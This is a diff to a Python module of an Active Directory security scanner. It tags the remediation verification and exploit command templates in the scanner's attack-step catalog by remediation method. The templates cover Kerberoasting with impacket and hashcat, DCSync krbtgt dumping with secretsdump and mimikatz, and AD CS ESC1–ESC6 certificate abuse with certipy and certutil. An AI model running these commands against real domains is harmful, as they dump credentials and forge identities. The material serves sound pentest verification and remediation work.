@@ -56,7 +56,9 @@ from adscan_core.reporting.remediation_tokens import (
     names_finding_object,
 )
 from adscan_core.reporting.verification_model import (
+    METHOD_ANY,
     commands_text,
+    writer_pending,
     legacy_text_from_items,
     legacy_text_to_items,
     normalize_verification,
@@ -1229,6 +1231,8 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     # ── Lateral movement / execution ────────────────────────────────────────
     _entry(
         "adminto",
+        vuln_key="cross_tier_local_admin",
+        source_tier_gated=True,
         support_kind="supported",
         support_reason="Confirm local admin access via SMB (AdminTo)",
         compromise_semantics="access_capability_only",
@@ -1251,6 +1255,8 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "sqlaccess",
+        vuln_key="cross_tier_sql_login",
+        source_tier_gated=True,
         support_kind="supported",
         support_reason="Confirm MSSQL authenticated access (SQLAccess)",
         compromise_semantics="access_capability_only",
@@ -1272,6 +1278,8 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "sqladmin",
+        vuln_key="cross_tier_sql_admin",
+        source_tier_gated=True,
         support_kind="supported",
         support_reason="Confirm MSSQL administrative access (SQLAdmin)",
         compromise_semantics="access_capability_only",
@@ -1621,6 +1629,8 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "canrdp",
+        vuln_key="cross_tier_remote_session",
+        source_tier_gated=True,
         support_kind="supported",
         support_reason="Confirm RDP login capability (CanRDP)",
         compromise_semantics="access_capability_only",
@@ -1642,6 +1652,8 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "canpsremote",
+        vuln_key="cross_tier_remote_session",
+        source_tier_gated=True,
         support_kind="supported",
         support_reason="Confirm remote PowerShell/WinRM capability (CanPSRemote)",
         compromise_semantics="access_capability_only",
@@ -1686,6 +1698,8 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "executedcom",
+        vuln_key="cross_tier_remote_session",
+        source_tier_gated=True,
         support_kind="unsupported",
         support_reason="Not implemented yet in ADscan",
         # A COM execution context on the host as the source user: an access
@@ -1884,7 +1898,8 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         can_fully_mitigate=True,
         mitre_technique_id="T1649",
         mitre_technique_name="Steal or Forge Authentication Certificates",
-        detection_event_ids=("4886", "4887"),
+        # 5137: the ADIDNS record the Kerberos relay registers for its listener.
+        detection_event_ids=("4886", "4887", "5137"),
         bh_native=False,
         bh_cypher_names=("ADCSESC8",),
         execution_relation_alias="coerceandrelayntlmtoadcs",
@@ -4073,6 +4088,22 @@ def _declared_step_findings() -> dict[str, str]:
     return out
 
 
+@lru_cache(maxsize=1)
+def _finding_relations() -> dict[str, tuple[str, ...]]:
+    """finding -> the relations :func:`step_finding_key` joins to it."""
+    out: dict[str, list[str]] = {}
+    for relation in ATTACK_STEP_CATALOG:
+        finding = step_finding_key(relation)
+        if finding:
+            out.setdefault(finding, []).append(relation)
+    return {finding: tuple(relations) for finding, relations in out.items()}
+
+
+def relations_for_finding(vuln_key: str) -> tuple[str, ...]:
+    """The step relations that are instances of a finding (empty: not an attack step)."""
+    return _finding_relations().get(str(vuln_key or "").strip(), ())
+
+
 def finding_refs_for_technique(
     relation: str, domains: Iterable[str]
 ) -> list[dict[str, str]]:
@@ -4086,8 +4117,7 @@ def finding_refs_for_technique(
     verification, instead of repeating them per technique. A technique with no
     finding of its own (structural scaffolding) yields no reference.
     """
-    entry = get_attack_step_entry(relation)
-    key = str(entry.vuln_key or "").strip() if entry is not None else ""
+    key = step_finding_key(relation)
     if not key:
         return []
     names = sorted({str(d).strip() for d in domains if str(d or "").strip()}, key=str.lower)
@@ -6846,7 +6876,11 @@ _ENVIRONMENT_CHANGE_DECLARATIONS: dict[str, tuple[str, ...]] = {
     # ESC7 grants itself the CA officer right and publishes the SubCA template
     # for the request, removing both afterwards (``adcs/esc_ca_manage.py``).
     "adcsesc7": ("ca_officer_added", "ca_template_enabled", "issued_certificate"),
-    "adcsesc8": ("issued_certificate",),
+    # The Kerberos-relay variant (chosen when the target has NTLM disabled) also
+    # writes a short-lived ADIDNS A record (the DNS-prefix alias). The NTLM
+    # variant writes no DNS record; the declaration is the honest superset of
+    # what ESC8 CAN change. Both are registered + settled through the ledger.
+    "adcsesc8": ("issued_certificate", "dns_record_added"),
     # ESC9 adds a shadow credential to the controlled account and swaps its UPN
     # to the target's for the request, restoring both afterwards
     # (``adcs/esc_principal_write.py::run_esc9``).
@@ -7605,6 +7639,21 @@ def _xl(intro: str, command: str) -> dict[str, str]:
     return {"platform": "linux", "audience": "pentester", "intro": intro, "command": command}
 
 
+def _for_methods(item: dict[str, str], *methods: str, fixed_when: str = "") -> dict[str, Any]:
+    """``item`` declared as the check of the finding's remediation ``methods``.
+
+    ``methods`` are the option keys of the step's finding (``step_finding_key``)
+    the command checks, or :data:`METHOD_ANY`. ``fixed_when`` is what its output
+    shows once fixed (a writer-pending marker until the writer delivers it; never
+    rendered while pending). Per-method verification, spec
+    ``docs/superpowers/specs/2026-12-12-per-method-verification-design.md``.
+    """
+    tagged: dict[str, Any] = {**item, "methods": list(methods)}
+    if fixed_when:
+        tagged["fixed_when"] = fixed_when
+    return tagged
+
+
 def _recipe(title: str, path: str) -> dict[str, str]:
     """A The Hacker Recipes reference (the source for identification and exploitation)."""
     return {"title": f"The Hacker Recipes: {title}", "url": f"https://www.thehacker.recipes/{path}"}
@@ -7687,45 +7736,69 @@ _ESC_FIND = _vl(
 _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     "kerberoasting": {
         "verify": (
-            _vw(
-                "List the service principal names registered on {target} and the "
-                "encryption types it accepts. Any value in servicePrincipalName "
-                "means every domain user can request a ticket encrypted with this "
-                "account's key.",
-                "Get-ADUser -Identity {target_identity} -Properties "
-                "servicePrincipalName,msDS-SupportedEncryptionTypes | Select-Object "
-                "SamAccountName,servicePrincipalName,msDS-SupportedEncryptionTypes",
+            _for_methods(
+                _vw(
+                    "List the service principal names registered on {target} and the "
+                    "encryption types it accepts. Any value in servicePrincipalName "
+                    "means every domain user can request a ticket encrypted with this "
+                    "account's key.",
+                    "Get-ADUser -Identity {target_identity} -Properties "
+                    "servicePrincipalName,msDS-SupportedEncryptionTypes | Select-Object "
+                    "SamAccountName,servicePrincipalName,msDS-SupportedEncryptionTypes",
+                ),
+                METHOD_ANY,
+                fixed_when="The account exposes no roastable service ticket because it has no service principal name or accepts only AES with a strong key.",
             ),
-            _vw(
-                "From any domain-joined machine, request a ticket for that service and "
-                "read the encryption type the domain controller chose. RC4-HMAC is the "
-                "weakest and the fastest to attack offline.",
-                "klist get {target_spn}",
+            _for_methods(
+                _vw(
+                    "From any domain-joined machine, request a ticket for that service and "
+                    "read the encryption type the domain controller chose. RC4-HMAC is the "
+                    "weakest and the fastest to attack offline.",
+                    "klist get {target_spn}",
+                ),
+                METHOD_ANY,
+                fixed_when="The domain controller issues an AES ticket for the service instead of RC4.",
             ),
-            _vl(
-                "Request the service ticket for {target} with the scan account. The "
-                "output is the hash an attacker would take offline, and requesting it "
-                "changes nothing in the directory.",
-                "impacket-GetUserSPNs " + _IMPACKET_K + " -request-user {target_identity} "
-                "'{domain}/{auth_user}:<password>'",
+            _for_methods(
+                _vl(
+                    "Request the service ticket for {target} with the scan account. The "
+                    "output is the hash an attacker would take offline, and requesting it "
+                    "changes nothing in the directory.",
+                    "impacket-GetUserSPNs " + _IMPACKET_K + " -request-user {target_identity} "
+                    "'{domain}/{auth_user}:<password>'",
+                ),
+                METHOD_ANY,
+                fixed_when="Requesting the service ticket yields no crackable RC4 hash.",
             ),
         ),
         "exploit": (
-            _xl(
-                "Save the service ticket for {target} to a file.",
-                "impacket-GetUserSPNs " + _IMPACKET_K + " -request-user {target_identity} "
-                "-outputfile kerberoast.hashes '{domain}/{executing_principal}:<password>'",
+            _for_methods(
+                _xl(
+                    "Save the service ticket for {target} to a file.",
+                    "impacket-GetUserSPNs " + _IMPACKET_K + " -request-user {target_identity} "
+                    "-outputfile kerberoast.hashes '{domain}/{executing_principal}:<password>'",
+                ),
+                METHOD_ANY,
+                fixed_when="There is no roastable service ticket to save.",
             ),
-            _xl(
-                "Crack it offline. Mode 13100 is an RC4 ticket ($krb5tgs$23$), 19600 "
-                "an AES128 ticket ($krb5tgs$17$) and 19700 an AES256 ticket "
-                "($krb5tgs$18$).",
-                "hashcat -m 13100 kerberoast.hashes <wordlist>",
+            _for_methods(
+                _xl(
+                    "Crack it offline. Mode 13100 is an RC4 ticket ($krb5tgs$23$), 19600 "
+                    "an AES128 ticket ($krb5tgs$17$) and 19700 an AES256 ticket "
+                    "($krb5tgs$18$).",
+                    "hashcat -m 13100 kerberoast.hashes <wordlist>",
+                ),
+                METHOD_ANY,
+                fixed_when="The recovered ticket no longer cracks because the account uses a strong or AES-only key.",
             ),
-            _xw(
-                "From a domain-joined Windows host, request the service ticket for "
-                "{target} and print it as a crackable hash.",
-                "Rubeus.exe kerberoast /user:{target_identity} /nowrap",
+            _for_methods(
+                _xw(
+                    "From a domain-joined Windows host, request the service ticket for "
+                    "{target} and print it as a crackable hash.",
+                    "Rubeus.exe kerberoast /user:{target_identity} /nowrap",
+                ),
+                METHOD_ANY,
+                fixed_when="Requesting the service ticket yields no crackable hash.",
             ),
         ),
         "references": (_recipe("Kerberoast", "ad/movement/kerberos/kerberoast"),),
@@ -7814,77 +7887,151 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "dcsync": {
         "verify": (
-            _vw(
-                "List every principal holding the two replication rights on the domain "
-                "object (Get-Changes and Get-Changes-All). Anything other than the "
-                "domain controllers, Domain Admins, Enterprise Admins and "
-                "Administrators can copy every password hash in the domain.",
-                "(Get-Acl \"AD:{domain_dn}\").Access | Where-Object { $_.ObjectType -in "
-                "'1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' "
-                "} | Select-Object IdentityReference,ObjectType,AccessControlType",
+            _for_methods(
+                _vw(
+                    "List every principal holding the two replication rights on the domain "
+                    "object (Get-Changes and Get-Changes-All). Anything other than the "
+                    "domain controllers, Domain Admins, Enterprise Admins and "
+                    "Administrators can copy every password hash in the domain.",
+                    "(Get-Acl \"AD:{domain_dn}\").Access | Where-Object { $_.ObjectType -in "
+                    "'1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' "
+                    "} | Select-Object IdentityReference,ObjectType,AccessControlType",
+                ),
+                "revoke_replication_right",
+                fixed_when="Only domain controllers and approved replication accounts hold the Get-Changes and Get-Changes-All extended rights on the domain head.",
             ),
-            _vl(
-                "Read the replication rights on the domain object with the scan "
-                "account. This is read-only.",
-                "nxc ldap {dc_ip} -u {auth_user} -p '<password>' -M daclread "
-                "-o TARGET_DN='{domain_dn}' ACTION=read RIGHTS=DCSync",
+            _for_methods(
+                _vl(
+                    "Read the replication rights on the domain object with the scan "
+                    "account. This is read-only.",
+                    "nxc ldap {dc_ip} -u {auth_user} -p '<password>' -M daclread "
+                    "-o TARGET_DN='{domain_dn}' ACTION=read RIGHTS=DCSync",
+                ),
+                "revoke_replication_right",
+                fixed_when="Reading the domain DACL no longer shows DCSync rights for this principal.",
             ),
         ),
+        "gaps": (
+        ),
         "exploit": (
-            _xl(
-                "Replicate the krbtgt secret as {source} through the directory "
-                "replication service. The same request returns any account's hash.",
-                "impacket-secretsdump " + "-k -dc-ip {dc_ip} -just-dc-user krbtgt "
-                "'{domain}/{executing_principal}:<password>@{dc_fqdn}'",
+            _for_methods(
+                _xl(
+                    "Replicate the krbtgt secret as {source} through the directory "
+                    "replication service. The same request returns any account's hash.",
+                    "impacket-secretsdump " + "-k -dc-ip {dc_ip} -just-dc-user krbtgt "
+                    "'{domain}/{executing_principal}:<password>@{dc_fqdn}'",
+                ),
+                "revoke_replication_right",
             ),
-            _xw(
-                "The same replication from a Windows host running as {source}.",
-                'mimikatz.exe "lsadump::dcsync /domain:{domain} /user:krbtgt" exit',
+            _for_methods(
+                _xw(
+                    "The same replication from a Windows host running as {source}.",
+                    'mimikatz.exe "lsadump::dcsync /domain:{domain} /user:krbtgt" exit',
+                ),
+                "revoke_replication_right",
+                fixed_when="A directory replication request from this principal is refused, so no account hashes can be dumped.",
+            ),
+            _for_methods(
+                _xl(
+                    "Rotating krbtgt twice and monitoring leaves the replication right intact, so this principal can still dump every password hash. Confirm whether a replication request still succeeds.",
+                    "impacket-secretsdump -k -dc-ip {dc_ip} -just-dc-user krbtgt '{domain}/{executing_principal}:<password>@{dc_fqdn}'",
+                ),
+                "rotate_krbtgt_twice_monitor_sync",
             ),
         ),
         "references": (_recipe("DCSync", "ad/movement/credentials/dumping/dcsync"),),
     },
     "adcsesc1": {
         "verify": (
-            _vw(
-                "Read {template}'s name flag and key usages. "
-                "CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT together with Client Authentication "
-                "means the requester chooses whose identity the certificate carries.",
-                _ESC_TEMPLATE_ATTRIBUTES,
+            _for_methods(
+                _vw(
+                    "Read {template}'s name flag and key usages. "
+                    "CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT together with Client Authentication "
+                    "means the requester chooses whose identity the certificate carries.",
+                    _ESC_TEMPLATE_ATTRIBUTES,
+                ),
+                "disable_enrollee_supplied_subject",
+                "restrict_enrolment_strip_authentication_ekus",
+                fixed_when="The template no longer allows both requester-supplied subjects and client authentication.",
             ),
-            _ESC_TEMPLATE_ENROLLERS,
-            _ESC_FIND,
+            _for_methods(
+                _ESC_TEMPLATE_ENROLLERS,
+                "restrict_template_enrollment",
+                "restrict_enrolment_strip_authentication_ekus",
+                fixed_when="Only authorised principals hold the enrollment right on the template.",
+            ),
+            # certipy reports ESC1 only for a published template the querying
+            # account can enroll in, without manager approval, with an
+            # enrollee-supplied subject and client authentication
+            # (Certipy commands/find.py, get_template_vulnerabilities), so the
+            # template leaves the list whichever method closed it.
+            _for_methods(
+                _ESC_FIND,
+                METHOD_ANY,
+                fixed_when="The template is no longer listed as vulnerable.",
+            ),
         ),
-        "exploit": (_ESC_REQUEST_AS_PRIVILEGED, _ESC_AUTH),
+        "exploit": (
+            _for_methods(
+                _ESC_REQUEST_AS_PRIVILEGED,
+                METHOD_ANY,
+                fixed_when="Certificate requests that name another principal as the subject are refused.",
+            ),
+            _for_methods(_ESC_AUTH, METHOD_ANY),
+        ),
         "references": (
             _recipe("Certificate templates", "ad/movement/adcs/certificate-templates"),
         ),
     },
     "adcsesc2": {
         "verify": (
-            _vw(
-                "Read {template}'s key usages. The Any Purpose usage (2.5.29.37.0), or "
-                "no usage at all, makes the certificate valid for client "
-                "authentication and for requesting certificates on behalf of others.",
-                _ESC_TEMPLATE_ATTRIBUTES,
+            _for_methods(
+                _vw(
+                    "Read {template}'s key usages. The Any Purpose usage (2.5.29.37.0), or "
+                    "no usage at all, makes the certificate valid for client "
+                    "authentication and for requesting certificates on behalf of others.",
+                    _ESC_TEMPLATE_ATTRIBUTES,
+                ),
+                "replace_purpose_no_eku_configuration",
+                "lock_down_enrollment_require_manager",
+                "require_manager_approval",
+                fixed_when="The template no longer allows Any Purpose or empty usage, so it cannot authenticate or request on behalf of others.",
             ),
-            _ESC_TEMPLATE_ENROLLERS,
-            _ESC_FIND,
+            _for_methods(
+                _ESC_TEMPLATE_ENROLLERS,
+                "restrict_template_enrollment",
+                fixed_when="Only authorised principals hold the enrollment right on the template.",
+            ),
+            _for_methods(
+                _ESC_FIND,
+                METHOD_ANY,
+                fixed_when="The template is no longer listed as vulnerable.",
+            ),
         ),
         "exploit": (
-            _xl(
-                "Request a certificate from {template}.",
-                "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} "
-                "-template {template_name} -out agent",
+            _for_methods(
+                _xl(
+                    "Request a certificate from {template}.",
+                    "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} "
+                    "-template {template_name} -out agent",
+                ),
+                METHOD_ANY,
             ),
-            _xl(
-                "Use it as an enrollment agent to request a User certificate on behalf "
-                "of {impersonated_user}.",
-                "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template User "
-                "-pfx agent.pfx -on-behalf-of '{netbios_domain}\\{impersonated_user}' "
-                "-out escalation",
+            _for_methods(
+                _xl(
+                    "Use it as an enrollment agent to request a User certificate on behalf "
+                    "of {impersonated_user}.",
+                    "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template User "
+                    "-pfx agent.pfx -on-behalf-of '{netbios_domain}\\{impersonated_user}' "
+                    "-out escalation",
+                ),
+                METHOD_ANY,
             ),
-            _ESC_AUTH,
+            _for_methods(
+                _ESC_AUTH,
+                METHOD_ANY,
+                fixed_when="Authenticating with a certificate from this template no longer returns a ticket for another principal.",
+            ),
         ),
         "references": (
             _recipe("Certificate templates", "ad/movement/adcs/certificate-templates"),
@@ -7892,28 +8039,50 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc3": {
         "verify": (
-            _vw(
-                "Read {template}'s key usages. The Certificate Request Agent usage "
-                "(1.3.6.1.4.1.311.20.2.1) with no manager approval lets any enrollee "
-                "request certificates on behalf of other users.",
-                _ESC_TEMPLATE_ATTRIBUTES,
+            _for_methods(
+                _vw(
+                    "Read {template}'s key usages. The Certificate Request Agent usage "
+                    "(1.3.6.1.4.1.311.20.2.1) with no manager approval lets any enrollee "
+                    "request certificates on behalf of other users.",
+                    _ESC_TEMPLATE_ATTRIBUTES,
+                ),
+                "require_manager_approval",
+                fixed_when="The template no longer includes the Certificate Request Agent usage without manager approval.",
             ),
-            _ESC_TEMPLATE_ENROLLERS,
-            _ESC_FIND,
+            _for_methods(
+                _ESC_TEMPLATE_ENROLLERS,
+                "restrict_template_enrollment",
+                fixed_when="Only authorised principals hold the enrollment right on the template.",
+            ),
+            _for_methods(
+                _ESC_FIND,
+                METHOD_ANY,
+                fixed_when="The template is no longer listed as vulnerable.",
+            ),
         ),
         "exploit": (
-            _xl(
-                "Request an enrollment agent certificate from {template}.",
-                "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} "
-                "-template {template_name} -out agent",
+            _for_methods(
+                _xl(
+                    "Request an enrollment agent certificate from {template}.",
+                    "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} "
+                    "-template {template_name} -out agent",
+                ),
+                METHOD_ANY,
             ),
-            _xl(
-                "Use it to request a User certificate on behalf of {impersonated_user}.",
-                "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template User "
-                "-pfx agent.pfx -on-behalf-of '{netbios_domain}\\{impersonated_user}' "
-                "-out escalation",
+            _for_methods(
+                _xl(
+                    "Use it to request a User certificate on behalf of {impersonated_user}.",
+                    "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template User "
+                    "-pfx agent.pfx -on-behalf-of '{netbios_domain}\\{impersonated_user}' "
+                    "-out escalation",
+                ),
+                METHOD_ANY,
             ),
-            _ESC_AUTH,
+            _for_methods(
+                _ESC_AUTH,
+                METHOD_ANY,
+                fixed_when="Authenticating with a certificate from this template no longer returns a ticket for another principal.",
+            ),
         ),
         "references": (
             _recipe("Certificate templates", "ad/movement/adcs/certificate-templates"),
@@ -7921,89 +8090,221 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
     },
     "adcsesc4": {
         "verify": (
-            _vw(
-                "List the write rights on {template}. A full-control, write, "
-                "WriteDacl or WriteOwner entry for a non-administrative principal lets "
-                "it reconfigure the template into an exploitable one.",
-                "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-                "(Get-Acl \"AD:CN={template_name}," + _ADCS_CONFIG_PATH + ",$cfg\").Access | "
-                "Where-Object { $_.ActiveDirectoryRights -match "
-                "'GenericAll|GenericWrite|WriteProperty|WriteDacl|WriteOwner' } | "
-                "Select-Object IdentityReference,ActiveDirectoryRights,AccessControlType",
+            _for_methods(
+                _vw(
+                    "List the write rights on {template}. A full-control, write, "
+                    "WriteDacl or WriteOwner entry for a non-administrative principal lets "
+                    "it reconfigure the template into an exploitable one.",
+                    "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
+                    "(Get-Acl \"AD:CN={template_name}," + _ADCS_CONFIG_PATH + ",$cfg\").Access | "
+                    "Where-Object { $_.ActiveDirectoryRights -match "
+                    "'GenericAll|GenericWrite|WriteProperty|WriteDacl|WriteOwner' } | "
+                    "Select-Object IdentityReference,ActiveDirectoryRights,AccessControlType",
+                ),
+                "revoke_template_write",
+                "reset_template_acl_default_pki",
+                fixed_when="No non-administrative principal holds write, WriteDacl, or WriteOwner rights on the template.",
             ),
-            _ESC_FIND,
+            _for_methods(
+                _ESC_FIND,
+                "revoke_template_write",
+                "reset_template_acl_default_pki",
+                fixed_when="The template is no longer listed as vulnerable.",
+            ),
         ),
         "exploit": (
-            _xl(
-                "Rewrite {template} into a vulnerable configuration, saving the "
-                "original to a file first.",
-                "certipy template -k -dc-host {dc_fqdn} " + _CERTIPY_AS_EXECUTOR + " "
-                "-template {template_name} -save-configuration {template_name}.json "
-                "-write-default-configuration",
+            _for_methods(
+                _xl(
+                    "Rewrite {template} into a vulnerable configuration, saving the "
+                    "original to a file first.",
+                    "certipy template -k -dc-host {dc_fqdn} " + _CERTIPY_AS_EXECUTOR + " "
+                    "-template {template_name} -save-configuration {template_name}.json "
+                    "-write-default-configuration",
+                ),
+                METHOD_ANY,
             ),
-            _ESC_REQUEST_AS_PRIVILEGED,
-            _ESC_AUTH,
-            _xl(
-                "Restore the template's original configuration.",
-                "certipy template -k -dc-host {dc_fqdn} " + _CERTIPY_AS_EXECUTOR + " "
-                "-template {template_name} -write-configuration {template_name}.json",
+            _for_methods(_ESC_REQUEST_AS_PRIVILEGED, METHOD_ANY),
+            _for_methods(
+                _ESC_AUTH,
+                METHOD_ANY,
+                fixed_when="Authenticating with a certificate from this template no longer returns a ticket for another principal.",
+            ),
+            _for_methods(
+                _xl(
+                    "Restore the template's original configuration.",
+                    "certipy template -k -dc-host {dc_fqdn} " + _CERTIPY_AS_EXECUTOR + " "
+                    "-template {template_name} -write-configuration {template_name}.json",
+                ),
+                METHOD_ANY,
             ),
         ),
         "references": (_recipe("Access controls", "ad/movement/adcs/access-controls"),),
     },
     "adcsesc5": {
-        "verify": (
-            _vw(
-                "List the write rights on the NTAuthCertificates object. Write access "
-                "for a non-administrative principal lets it make the domain trust a "
-                "certificate authority it controls.",
-                "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-                "(Get-Acl \"AD:CN=NTAuthCertificates,CN=Public Key Services,CN=Services,$cfg\").Access | "
-                "Where-Object { $_.ActiveDirectoryRights -match "
-                "'GenericAll|GenericWrite|WriteProperty|WriteDacl|WriteOwner' } | "
-                "Select-Object IdentityReference,ActiveDirectoryRights,AccessControlType",
-            ),
-            _vw(
-                "List the certificate authorities the domain currently trusts for "
-                "logon.",
-                "certutil -viewstore -enterprise NTAuth",
-            ),
-            _ESC_FIND,
-        ),
-        "exploit": (
-            _xw(
-                "Publish a certificate authority you control into the NTAuth store, so "
-                "certificates it signs are accepted for domain logon. Remove it again "
-                "afterwards.",
-                "certutil -dspublish -f <rogue_ca_certificate> NTAuthCA",
-            ),
-            _xl(
-                "Forge a certificate for {impersonated_user} signed by that authority.",
-                "certipy forge -ca-pfx <rogue_ca_pfx> -upn {impersonated_user}@{domain} "
-                "-sid <privileged_user_sid> -out escalation",
-            ),
-            _ESC_AUTH,
-        ),
-        "references": (_recipe("Access controls", "ad/movement/adcs/access-controls"),),
+        "verify": [
+            {
+                "platform": "windows",
+                "audience": "sysadmin",
+                "intro": (
+                    "List the write rights on the NTAuthCertificates object. Write access for a "
+                    "non-administrative principal lets it make the domain trust a certificate "
+                    "authority it controls."
+                ),
+                "command": "$cfg = (Get-ADRootDSE).configurationNamingContext\n(Get-Acl \"AD:CN=NTAuthCertificates,CN=Public Key Services,CN=Services,$cfg\").Access | Where-Object { $_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteProperty|WriteDacl|WriteOwner' } | Select-Object IdentityReference,ActiveDirectoryRights,AccessControlType",
+                "methods": ["remove_pki_object_write_access"],
+                "fixed_when": "Non-administrative write access to the NTAuthCertificates object is removed.",
+            },
+            {
+                "platform": "windows",
+                "audience": "sysadmin",
+                "intro": "List the certificate authorities the domain currently trusts for logon.",
+                "command": "certutil -viewstore -enterprise NTAuth",
+                "methods": ["remove_pki_object_write_access"],
+                "fixed_when": (
+                    "The NTAuth store contains only authorities the organisation deliberately "
+                    "trusts."
+                ),
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
+                    "List the vulnerable templates and authorities with the scan account. This is "
+                    "read-only and requests no certificate."
+                ),
+                "command": (
+                    "certipy find -k -dc-host {dc_fqdn} -dc-ip {dc_ip} -u {auth_user}@{domain} -p "
+                    "'<password>' -vulnerable -stdout"
+                ),
+                "methods": ["remove_pki_object_write_access"],
+                "fixed_when": "ADCS enumeration no longer reports the ESC5 write exposure.",
+            },
+        ],
+        "exploit": [
+            {
+                "platform": "windows",
+                "audience": "pentester",
+                "intro": (
+                    "Publish a certificate authority you control into the NTAuth store, so "
+                    "certificates it signs are accepted for domain logon. Remove it again "
+                    "afterwards."
+                ),
+                "command": "certutil -dspublish -f <rogue_ca_certificate> NTAuthCA",
+                "methods": ["remove_pki_object_write_access"],
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": "Forge a certificate for {impersonated_user} signed by that authority.",
+                "command": (
+                    "certipy forge -ca-pfx <rogue_ca_pfx> -upn {impersonated_user}@{domain} -sid "
+                    "<privileged_user_sid> -out escalation"
+                ),
+                "methods": ["remove_pki_object_write_access"],
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
+                    "Authenticate with the issued certificate. The domain controller returns a "
+                    "ticket for {impersonated_user} and the tool recovers its NT hash."
+                ),
+                "command": "certipy auth -pfx escalation.pfx -dc-ip {dc_ip}",
+                "methods": ["remove_pki_object_write_access"],
+                "fixed_when": "Domain logon no longer accepts a certificate forged by a rogue authority.",
+            },
+            {
+                "platform": "windows",
+                "audience": "pentester",
+                "intro": (
+                    "Auditing only logs ACL changes, and tighter host controls leave the "
+                    "rogue-authority write permission intact. The attack still works until that "
+                    "write access is removed."
+                ),
+                "command": "certutil -dspublish -f <rogue_ca_certificate> NTAuthCA",
+                "methods": ["tighten_control_ca_host_audit"],
+            },
+            {
+                "platform": "linux",
+                "audience": "pentester",
+                "intro": (
+                    "Forge a privileged user certificate signed by the rogue CA published in "
+                    "NTAuth and authenticate. Tighter host control and auditing alone leave the "
+                    "compromise standing."
+                ),
+                "command": (
+                    "certipy forge -ca-pfx <rogue_ca_pfx> -upn {impersonated_user}@{domain} -sid "
+                    "<privileged_user_sid> -out escalation"
+                ),
+                "methods": ["tighten_control_ca_host_audit"],
+            },
+        ],
+        "gaps": [
+            {
+                "method": "tighten_control_ca_host_audit",
+                "kind": "verify",
+                "reason": (
+                    "No directory read confirms tighter CA host controls or active auditing, so "
+                    "verify both directly on the CA host and in the audit policy."
+                ),
+            },
+        ],
+        "references": [
+            {
+                "title": "The Hacker Recipes: Access controls",
+                "url": "https://www.thehacker.recipes/ad/movement/adcs/access-controls",
+            },
+        ],
     },
     "adcsesc6": {
         "verify": (
-            _vw(
-                "Read the policy flags of {ca_name} on the authority's server. "
-                "EDITF_ATTRIBUTESUBJECTALTNAME2 lets any enrollee add an arbitrary "
-                "identity to any certificate it requests.",
-                "certutil -config '<ca_host>\\{ca_name}' -getreg policy\\EditFlags",
+            _for_methods(
+                _vw(
+                    "Read the policy flags of {ca_name} on the authority's server. "
+                    "EDITF_ATTRIBUTESUBJECTALTNAME2 lets any enrollee add an arbitrary "
+                    "identity to any certificate it requests.",
+                    "certutil -config '<ca_host>\\{ca_name}' -getreg policy\\EditFlags",
+                ),
+                "disable_request_supplied_san_on_ca",
+                fixed_when="The CA policy flags no longer include EDITF_ATTRIBUTESUBJECTALTNAME2, so requesters cannot supply an arbitrary subject alternative name.",
             ),
-            _ESC_FIND,
+            _for_methods(
+                _ESC_FIND,
+                "disable_request_supplied_san_on_ca",
+                fixed_when="ADCS enumeration no longer reports the ESC6 flag on the authority.",
+            ),
+            _for_methods(
+                _xw(
+                    "Verify that every domain controller enforces strong certificate binding in Full mode so certificates with a mismatched SAN are rejected.",
+                    "Get-ItemProperty -Path 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Kdc' -Name StrongCertificateBindingEnforcement",
+                ),
+                "lock_down_enrollment_enforce_strong",
+            ),
+        ),
+        "gaps": (
         ),
         "exploit": (
-            _xl(
-                "Request a certificate from any client-authentication template, "
-                "adding {impersonated_user} as the subject alternative name.",
-                "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template User "
-                "-upn {impersonated_user}@{domain} -sid <privileged_user_sid> -out escalation",
+            _for_methods(
+                _xl(
+                    "Request a certificate from any client-authentication template, "
+                    "adding {impersonated_user} as the subject alternative name.",
+                    "certipy req " + _CERTIPY_AS_EXECUTOR + " -ca {ca_name} -template User "
+                    "-upn {impersonated_user}@{domain} -sid <privileged_user_sid> -out escalation",
+                ),
+                "disable_request_supplied_san_on_ca",
             ),
-            _ESC_AUTH,
+            _for_methods(
+                _ESC_AUTH,
+                "disable_request_supplied_san_on_ca",
+                fixed_when="Requests with an arbitrary subject alternative name no longer produce a certificate that authenticates as another identity.",
+            ),
+            _for_methods(
+                _xl(
